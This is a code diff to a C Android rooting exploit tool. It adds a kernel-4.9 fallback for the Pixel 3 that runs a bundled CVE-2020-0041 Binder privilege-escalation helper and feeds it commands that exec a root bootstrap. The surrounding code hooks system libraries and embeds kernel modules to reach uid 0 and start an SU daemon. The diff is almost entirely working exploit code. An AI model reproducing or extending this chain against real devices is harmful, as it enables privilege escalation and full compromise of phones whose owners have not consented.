@@ -5,6 +5,7 @@
 #include <unistd.h>
 #include <fcntl.h>
 #include <errno.h>
+#include <signal.h>
 #include <sched.h>
 #include <sys/syscall.h>
 #include <sys/types.h>
@@ -19,7 +20,7 @@
 #include "aes256.h"
 #include "ko_select.h"
 
-static const char kCrashDump[] = "/apex/com.android.runtime/bin/crash_dump64";
+static const char *kCrashDump = "/apex/com.android.runtime/bin/crash_dump64";
 static char    *libcxx_ko_target;
 
 static int      g_encap_port;
@@ -27,6 +28,8 @@ static int      g_sender_port;
 static uint32_t g_spi;
 static uint8_t  g_aes_key[32];
 static uint32_t g_seq = 1;
+static char     g_native_lib_dir[512];
+static pid_t    g_fallback_pid = -1;
 struct PatchRestore {
     const char *lib;
     uint64_t    tramp_aligned;
@@ -270,6 +273,8 @@ asm(
     "dfroot_ko_16_6_12_start:\n.incbin \"ko/dfroot-android16-6.12.ko\"\ndfroot_ko_16_6_12_end:\n"
     ".global dfroot_ko_17_6_18_start\n.global dfroot_ko_17_6_18_end\n"
     "dfroot_ko_17_6_18_start:\n.incbin \"ko/dfroot-android17-6.18.ko\"\ndfroot_ko_17_6_18_end:\n"
+    ".global dfroot_ko_10_4_9_start\n.global dfroot_ko_10_4_9_end\n"
+    "dfroot_ko_10_4_9_start:\n.incbin \"ko/dfroot-android10-pixel3-4.9.185.ko\"\ndfroot_ko_10_4_9_end:\n"
 );
 
 asm(
@@ -525,7 +530,129 @@ static int hex_to_bytes(const char *hex, uint8_t *out, size_t len) {
 
 static void usage(const char *argv0) {
     fprintf(stderr,
-            "usage: %s --encap-port N --sender-port N --spi N --aes-key HEX\n", argv0);
+            "usage: %s --encap-port N --sender-port N --spi N --aes-key HEX [--native-lib-dir DIR]\n", argv0);
+}
+
+/* Linux 4.9's esp_input() always calls skb_cow_data(), which pulls every
+ * page-cache frag into a linear copy before decryption, so the 5.4 IPsec
+ * page-cache write primitive does not exist there. Pixel 3 (blueline,
+ * Android 10, 4.9.185) instead uses the bundled CVE-2020-0041 Binder
+ * credential escalation to reach uid 0 + permissive SELinux and then runs
+ * the same bootstrap chain. */
+static int is_kernel_4_9(void) {
+    struct utsname u;
+    if (uname(&u) != 0) return 0;
+    int major = 0, minor = 0;
+    if (sscanf(u.release, "%d.%d", &major, &minor) != 2) return 0;
+    return major == 4 && minor == 9;
+}
+
+static int start_pixel3_fallback(void) {
+    char poc[600];
+    if (g_native_lib_dir[0])
+        snprintf(poc, sizeof(poc), "%s/libcve20200041.so", g_native_lib_dir);
+    else
+        snprintf(poc, sizeof(poc), "/system/bin/cve-2020-0041");
+    if (access(poc, F_OK) != 0) {
+        printf("patch: ERROR - Pixel 3 fallback helper missing (%s)\n", poc);
+        return -1;
+    }
+    printf("patch: kernel 4.9 -> CVE-2020-0041 fallback\n");
+
+    int pfd[2];
+    if (pipe(pfd) != 0) {
+        printf("patch: ERROR - fallback pipe failed: %s\n", strerror(errno));
+        return -1;
+    }
+    pid_t pid = fork();
+    if (pid < 0) {
+        printf("patch: ERROR - fallback fork failed: %s\n", strerror(errno));
+        close(pfd[0]); close(pfd[1]);
+        return -1;
+    }
+    if (pid == 0) {
+        close(pfd[1]);
+        if (dup2(pfd[0], STDIN_FILENO) < 0) _exit(126);
+        if (pfd[0] != STDIN_FILENO) close(pfd[0]);
+        /* Do not keep the app's stdout pipe open across apd/am children. */
+        int logfd = open("/data/user_de/0/df.root/df_pixel3.log",
+                         O_CREAT | O_WRONLY | O_TRUNC, 0644);
+        if (logfd >= 0) {
+            dup2(logfd, STDOUT_FILENO);
+            dup2(logfd, STDERR_FILENO);
+            if (logfd > STDERR_FILENO) close(logfd);
+        } else {
+            int devnull = open("/dev/null", O_WRONLY);
+            if (devnull >= 0) {
+                dup2(devnull, STDOUT_FILENO);
+                dup2(devnull, STDERR_FILENO);
+                if (devnull > STDERR_FILENO) close(devnull);
+            }
+        }
+        execl(poc, "cve-2020-0041", NULL);
+        _exit(127);
+    }
+
+    close(pfd[0]);
+    const char *cmds =
+        "touch /dev/df\n"
+        "touch /data/user_de/0/df.root/dfm0\n"
+        "exec /data/user_de/0/df.root/bootstrap\n";
+    size_t left = strlen(cmds);
+    const char *wp = cmds;
+    while (left > 0) {
+        ssize_t n = write(pfd[1], wp, left);
+        if (n < 0) {
+            if (errno == EINTR) continue;
+            break;
+        }
+        wp += n;
+        left -= (size_t)n;
+    }
+    close(pfd[1]);
+    g_fallback_pid = pid;
+    return 0;
+}
+
+static void stop_pixel3_fallback(void) {
+    if (g_fallback_pid > 0) {
+        kill(g_fallback_pid, SIGKILL);
+        TEMP_FAILURE_RETRY(waitpid(g_fallback_pid, NULL, 0));
+        g_fallback_pid = -1;
+    }
+}
+
+/* Markers live in the app's device-protected data directory (the LKM and
+ * bootstrap both write there). Unlike /dev they survive a reboot, so a stale
+ * dfm6 from an earlier run would make the poll below report success before
+ * this run's hook ever fires. Clear them at the start of every run. */
+static void clear_stale_markers(void) {
+    static const char *const paths[] = {
+        "/data/user_de/0/df.root/dfm0",
+        "/data/user_de/0/df.root/dfm1",
+        "/data/user_de/0/df.root/dfm_target_ok",
+        "/data/user_de/0/df.root/dfm_target_missing",
+        "/data/user_de/0/df.root/dfm_boot_ok",
+        "/data/user_de/0/df.root/dfm_boot_missing",
+        "/data/user_de/0/df.root/dfm_ksud_ok",
+        "/data/user_de/0/df.root/dfm_ksud_missing",
+        "/data/user_de/0/df.root/dfme0",
+        "/data/user_de/0/df.root/dfm2",
+        "/data/user_de/0/df.root/dfmw0",
+        "/data/user_de/0/df.root/dfm3",
+        "/data/user_de/0/df.root/dfmw1",
+        "/data/user_de/0/df.root/dfm4",
+        "/data/user_de/0/df.root/dfme1",
+        "/data/user_de/0/df.root/dfm5",
+        "/data/user_de/0/df.root/dfm_kp_ok",
+        "/data/user_de/0/df.root/dfm_kp_fail",
+        "/data/user_de/0/df.root/dfm6",
+        "/data/user_de/0/df.root/dfme2",
+        "/data/user_de/0/df.root/df_apd_result.txt",
+        "/data/user_de/0/df.root/df_pixel3.log",
+    };
+    for (size_t i = 0; i < sizeof(paths) / sizeof(paths[0]); i++)
+        unlink(paths[i]);
 }
 
 static int setup(int argc, char **argv) {
@@ -544,6 +671,10 @@ static int setup(int argc, char **argv) {
             spi = (uint32_t)strtoul(argv[++i], NULL, 0);
         else if (!strcmp(a, "--aes-key") && i + 1 < argc)
             have_aes = hex_to_bytes(argv[++i], aes_key, sizeof(aes_key)) == 0;
+        else if (!strcmp(a, "--native-lib-dir") && i + 1 < argc) {
+            strncpy(g_native_lib_dir, argv[++i], sizeof(g_native_lib_dir) - 1);
+            g_native_lib_dir[sizeof(g_native_lib_dir) - 1] = '\0';
+        }
         else { usage(argv[0]); return 2; }
     }
     if (!encap_port || !sender_port || !spi || !have_aes) {
@@ -553,6 +684,14 @@ static int setup(int argc, char **argv) {
         fprintf(stderr, "invalid port number\n");
         return 2;
     }
+
+    // Android 10 still has crash_dump64 under /system/bin; Android 12+ moved
+    // it into the ART apex. Pick whichever exists on this device.
+    if (access(kCrashDump, F_OK) != 0 &&
+        access("/system/bin/crash_dump64", F_OK) == 0)
+        kCrashDump = "/system/bin/crash_dump64";
+
+    clear_stale_markers();
 
     g_encap_port  = encap_port;
     g_sender_port = sender_port;
@@ -567,6 +706,7 @@ static int setup(int argc, char **argv) {
 
     printf("=== setup ===\n");
     printf("found ko_target: %s\n", ko_target);
+    printf("crash_dump: %s\n", kCrashDump);
     printf("encap port: %d\n", encap_port);
     printf("spi: 0x%x\n", spi);
     return 0;
@@ -576,29 +716,37 @@ static int exploit(void) {
     printf("\n=== exploit (patching files) ===\n");
 
     int rc = 3;
-    if (patch_helper()) goto done;
-    if (patch_ko()) goto done;
-    int hook_rc = patch_hook("/system/lib64/libbase.so",
-                             "_ZN7android4base10LogMessageD2Ev",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
-    if (hook_rc != 0)
-        hook_rc = patch_hook("/system/lib64/libbase.so",
-                             "_ZN7android4base10LogMessageD1Ev",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
-    if (hook_rc != 0)
-        hook_rc = patch_hook("/system/lib64/libc++.so",
-                             "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
-                             libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
-                             &g_libcxx_r);
-    if (hook_rc) goto done;
+    int fallback = 0;
+    if (is_kernel_4_9()) {
+        if (start_pixel3_fallback() != 0) goto done;
+        fallback = 1;
+        rc = 2;
+        printf("\n=== init  ===\n");
+    } else {
+        if (patch_helper()) goto done;
+        if (patch_ko()) goto done;
+        int hook_rc = patch_hook("/system/lib64/libbase.so",
+                                 "_ZN7android4base10LogMessageD2Ev",
+                                 libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                                 &g_libcxx_r);
+        if (hook_rc != 0)
+            hook_rc = patch_hook("/system/lib64/libbase.so",
+                                 "_ZN7android4base10LogMessageD1Ev",
+                                 libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                                 &g_libcxx_r);
+        if (hook_rc != 0)
+            hook_rc = patch_hook("/system/lib64/libc++.so",
+                                 "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
+                                 libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
+                                 &g_libcxx_r);
+        if (hook_rc) goto done;
 
-    rc = 2;
-    usleep(500000);
-    
-    printf("\n=== init  ===\n");
-    createOrphanProcess();
+        rc = 2;
+        usleep(500000);
+
+        printf("\n=== init  ===\n");
+        createOrphanProcess();
+    }
 
     static const struct {
         const char *path;
@@ -606,29 +754,35 @@ static int exploit(void) {
         int         rc;
     } markers[] = {
         { "/dev/df",                        "libc++: loading custom module",                    -1 },
-        { "/dev/dfm0",   "kernel module: launching bootstrap",               -1 },
-        { "/dev/dfm1",   "bootstrap: loading app preferences file",          -1 },
-        { "/dev/dfm_target_ok", "bootstrap: /vendor/lib64/libstagefrighthw.so exists", -1 },
-        { "/dev/dfm_target_missing", "bootstrap: WARNING - target library missing",    -1 },
-        { "/dev/dfm_boot_ok",   "bootstrap: /data/user_de/0/df.root/bootstrap exists", -1 },
-        { "/dev/dfm_boot_missing", "bootstrap: ERROR - bootstrap binary missing",      1 },
-        { "/dev/dfm_ksud_ok",   "bootstrap: ksud/apd binary exists",                 -1 },
-        { "/dev/dfm_ksud_missing", "bootstrap: ERROR - ksud/apd binary missing",      1 },
-        { "/dev/dfme0",  "bootstrap: ERROR - reading prefs failed",           1 },
-        { "/dev/dfm2",   "bootstrap: cloning zygote env",                    -1 },
-        { "/dev/dfmw0",  "bootstrap: WARNING - clone zygote env failed",     -1 },
-        { "/dev/dfm3",   "bootstrap: setting partitions ro",                 -1 },
-        { "/dev/dfmw1",  "bootstrap: WARNING - set partitions ro failed",    -1 },
-        { "/dev/dfm4",   "bootstrap: disabling ksu modules",                 -1 },
-        { "/dev/dfme1",  "bootstrap: ERROR - disable modules failed",         1 },
-        { "/dev/dfm5",   "bootstrap: starting SU daemon",                    -1 },
-        { "/dev/dfm6",   "ksud start: SUCCESS",                               0 },
-        { "/dev/dfme2",  "ksud start: ERROR - ksud nonzero exit",             1 },
+        { "/data/user_de/0/df.root/dfm0",   "kernel module: launching bootstrap",               -1 },
+        { "/data/user_de/0/df.root/dfm1",   "bootstrap: loading app preferences file",          -1 },
+        { "/data/user_de/0/df.root/dfm_target_ok", "bootstrap: /vendor/lib64/libstagefrighthw.so exists", -1 },
+        { "/data/user_de/0/df.root/dfm_target_missing", "bootstrap: WARNING - target library missing",    -1 },
+        { "/data/user_de/0/df.root/dfm_boot_ok",   "bootstrap: /data/user_de/0/df.root/bootstrap exists", -1 },
+        { "/data/user_de/0/df.root/dfm_boot_missing", "bootstrap: ERROR - bootstrap binary missing",      1 },
+        { "/data/user_de/0/df.root/dfm_ksud_ok",   "bootstrap: ksud/apd binary exists",                 -1 },
+        { "/data/user_de/0/df.root/dfm_ksud_missing", "bootstrap: ERROR - ksud/apd binary missing",      1 },
+        { "/data/user_de/0/df.root/dfme0",  "bootstrap: ERROR - reading prefs failed",           1 },
+        { "/data/user_de/0/df.root/dfm2",   "bootstrap: cloning zygote env",                    -1 },
+        { "/data/user_de/0/df.root/dfmw0",  "bootstrap: WARNING - clone zygote env failed",     -1 },
+        { "/data/user_de/0/df.root/dfm3",   "bootstrap: setting partitions ro",                 -1 },
+        { "/data/user_de/0/df.root/dfmw1",  "bootstrap: WARNING - set partitions ro failed",    -1 },
+        { "/data/user_de/0/df.root/dfm4",   "bootstrap: disabling ksu modules",                 -1 },
+        { "/data/user_de/0/df.root/dfme1",  "bootstrap: ERROR - disable modules failed",         1 },
+        { "/data/user_de/0/df.root/dfm5",   "bootstrap: starting SU daemon",                    -1 },
+        { "/data/user_de/0/df.root/dfm6",   "ksud start: SUCCESS",                               0 },
+        { "/data/user_de/0/df.root/dfme2",  "ksud start: ERROR - ksud nonzero exit",             1 },
     };
     int seen[sizeof(markers)/sizeof(markers[0])] = {0};
 
-    for (int elapsed = 0; elapsed < 10000; elapsed += 10) {
+    int poll_ms = fallback ? 45000 : 10000;
+    for (int elapsed = 0; elapsed < poll_ms; elapsed += 10) {
         usleep(10000);
+        if (fallback && g_fallback_pid > 0) {
+            int st;
+            pid_t r = waitpid(g_fallback_pid, &st, WNOHANG);
+            if (r == g_fallback_pid) g_fallback_pid = -1;
+        }
         for (size_t j = 0; j < sizeof(markers)/sizeof(markers[0]); j++) {
             if (!seen[j] && access(markers[j].path, F_OK) == 0) {
                 seen[j] = 1;
@@ -639,6 +793,7 @@ static int exploit(void) {
     }
     printf("timeout: ERROR - check logcat & dmesg\n");
 done:
+    stop_pixel3_fallback();
     if (rc == 3) printf("patch: ERROR - failed to patch files\n");
     return rc;
 }
